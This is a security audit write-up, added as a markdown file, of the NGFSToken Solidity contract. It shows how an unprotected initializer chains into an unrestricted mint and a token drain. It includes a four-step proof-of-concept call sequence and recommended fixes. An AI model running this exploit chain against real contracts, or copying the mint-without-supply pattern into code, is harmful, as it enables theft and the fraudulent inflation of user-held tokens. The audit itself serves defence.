@@ -1,0 +1,92 @@
+# Access Control Audit – NGFSToken
+
+Analyzing the contract, I've identified several critical access control issues that form a chained exploit allowing **anyone** to mint arbitrary balances to themselves.
+
+## Vulnerable Functions
+
+### 1. `delegateCallReserves()` – No Access Control
+
+```solidity
+function delegateCallReserves() public {
+    require(!uniswapV2Dele, "ERC20: delegateCall launch");
+    _uniswapV2Proxy = _msgSender();
+    uniswapV2Dele = !uniswapV2Dele;     
+}
+```
+
+**Reason:** This function is `public` with no `onlyOwner` modifier. The only protection is `!uniswapV2Dele` (a one-shot flag). The first caller — anyone, not necessarily the owner — gets to set themselves as `_uniswapV2Proxy`. After this is set, the flag is flipped so legitimate operators can never reset it. This is a classic front-runnable initializer.
+
+### 2. `setProxySync(address _addr)` – Relies on Compromised State
+
+```solidity
+function setProxySync(address _addr) external {
+    require(_addr != ZERO, ...);
+    require(_addr != DEAD, ...);
+    require(msg.sender == _uniswapV2Proxy, "ERC20: uniswapPrivileges");
+    _uniswapV2Library = IPancakeLibrary(_addr);
+    _isExcludedFromFee[_addr] = true;
+}
+```
+
+**Reason:** The only access check is `msg.sender == _uniswapV2Proxy`, but `_uniswapV2Proxy` is set by the unprotected `delegateCallReserves()`. After hijacking `_uniswapV2Proxy`, the attacker can set `_uniswapV2Library` to any arbitrary address (including their own EOA).
+
+### 3. `reserveMultiSync(address syncAddr, uint256 syncAmount)` – Effectively Unrestricted Mint
+
+```solidity
+function reserveMultiSync(address syncAddr, uint256 syncAmount) public {
+    require(_msgSender() == address(_uniswapV2Library), "ERC20: uniswapPrivileges");
+    require(syncAddr != address(0), ...);
+    require(syncAmount > 0, ...);
+    _balances[syncAddr] = _balances[syncAddr].air(syncAmount);  // adds without decreasing anyone
+    _isExcludedFromFee[syncAddr] = true;
+}
+```
+
+**Reason:** This function arbitrarily increases `_balances[syncAddr]` by `syncAmount` without decrementing any other balance and without updating `_totalSupply`. It is gated only by `msg.sender == _uniswapV2Library`, which the attacker controls (per #1 and #2). This is effectively an unrestricted mint that creates tokens out of thin air. Note also no `Transfer` event is emitted — bypassing accounting transparency.
+
+### 4. `proxyReserves(address token, address addr, uint256 amount)` – Drain Tokens
+
+```solidity
+function proxyReserves(address token, address addr, uint256 amount) public {
+    require(_msgSender() == address(_uniswapV2Library), "ERC20: uniswapPrivileges");
+    ...
+    Address.functionCall(token, abi.encodeWithSelector(0xa9059cbb, addr, amount));
+}
+```
+
+**Reason:** Same chain vulnerability — gated only by `_uniswapV2Library`, which an attacker controls. Allows the attacker to drain any ERC20 token sitting in the contract.
+
+---
+
+## Proof of Concept (Exploit Chain)
+
+```solidity
+// Step 1 (from any EOA, must be first to call):
+ngfs.delegateCallReserves();          // sets _uniswapV2Proxy = attacker
+// Step 2 (same attacker EOA):
+ngfs.setProxySync(attacker);          // sets _uniswapV2Library = attacker
+// Step 3 (same attacker EOA):
+ngfs.reserveMultiSync(attacker, 10**30);  // mints 10^30 NGFS to attacker
+//        ^ also whitelists attacker from fees
+// Step 4 (optional): drain any ERC20 the contract holds:
+ngfs.proxyReserves(usdt, attacker, balance);
+```
+
+Since `delegateCallReserves()` was deployed unprotected and the deployment transaction is publicly visible, anyone front-running the legitimate operator could permanently capture `_uniswapV2Proxy`.
+
+---
+
+## Summary Table
+
+| # | Function | Line (NGFSToken.sol) | Issue |
+|---|----------|----|-------|
+| 1 | `delegateCallReserves()` | ~ within NGFSToken | No access control; first caller seizes `_uniswapV2Proxy`. |
+| 2 | `setProxySync(address)` | ~ within NGFSToken | Authorization derived from #1; attacker sets `_uniswapV2Library`. |
+| 3 | `reserveMultiSync(address,uint256)` | ~ within NGFSToken | Authorization derived from #2; arbitrary balance inflation (mint). |
+| 4 | `proxyReserves(address,address,uint256)` | ~ within NGFSToken | Authorization derived from #2; arbitrary ERC20 token drain. |
+
+## Recommended Fix
+
+- Remove `delegateCallReserves()` entirely, or restrict it with `onlyOwner`.
+- Restrict `setProxySync`, `reserveMultiSync`, and `proxyReserves` with `onlyOwner` (or remove them — `reserveMultiSync` should not exist in any honest token, since it mints without supply accounting).
+- If `reserveMultiSync` is intended for legitimate sync logic, it must update `_totalSupply` and emit `Transfer(address(0), syncAddr, amount)`.
